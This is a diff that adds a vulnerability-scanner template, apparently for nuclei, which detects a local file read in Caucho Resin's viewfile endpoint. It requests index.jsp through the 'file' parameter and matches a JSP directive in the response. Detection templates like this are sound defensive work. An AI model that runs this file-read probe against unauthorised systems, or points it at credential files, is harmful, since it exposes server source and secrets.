@@ -1,0 +1,23 @@
+id: resin-viewfile-lfr
+info:
+  name: Caucho Resin LFR
+  severity: high
+  tags:
+  - resin
+  - caucho
+  - lfr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/resin-doc/viewfile/?file=index.jsp'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '%@ page session="false" import="com.caucho.vfs.*, com.caucho.server.webapp.*" %'
